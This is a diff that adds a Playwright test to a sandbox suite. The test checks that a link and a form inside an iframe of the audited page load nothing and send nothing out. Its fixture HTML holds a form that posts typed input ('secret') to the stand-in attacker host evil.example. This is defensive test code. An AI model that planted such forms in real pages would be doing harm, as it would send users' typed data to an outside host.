@@ -79,4 +79,29 @@ test.describe('sandbox spike', () => {
       },
     ]);
   });
+
+  test('clicking a link or submitting a form inside the audited page loads nothing (R2.8)', async ({
+    page,
+    baseURL,
+  }) => {
+    const requests = await recordRequests(page, baseURL ?? '');
+    await openHarness(page);
+    await hauntHtml(
+      page,
+      '<!doctype html><html lang="en"><head><title>t</title></head><body><a id="out" href="https://evil.example/next">Next</a><form action="https://evil.example/submit" method="post"><input id="q" name="q" aria-label="q"><button id="send">Send</button></form></body></html>',
+    );
+    await readResult(page);
+
+    const frame = page.frameLocator('iframe[title="Audited page"]');
+    await frame.locator('#out').click();
+    await frame.locator('#q').fill('secret');
+    await frame.locator('#send').click();
+    await page.waitForTimeout(1000);
+
+    // Still the same document: the link and the form are still there with the typed value.
+    await expect(frame.locator('#out')).toBeVisible();
+    await expect(frame.locator('#q')).toHaveValue('secret');
+    expect(requests.foreign()).toEqual([]);
+    expect(requests.all().filter((url) => url.includes('evil.example'))).toEqual([]);
+  });
 });
